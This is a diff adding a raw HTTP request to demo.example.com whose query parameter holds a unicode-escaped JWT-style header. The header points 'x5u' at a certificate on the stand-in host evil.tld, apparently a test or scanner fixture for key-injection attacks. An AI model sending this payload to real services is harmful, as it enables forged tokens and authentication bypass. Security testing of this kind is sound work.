@@ -1,0 +1,4 @@
+GET /a?page={\u0022x5u\u0022:\u0022http://evil.tld/cert.pem\u0022,\u0022alg\u0022:\u0022RS256\u0022} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
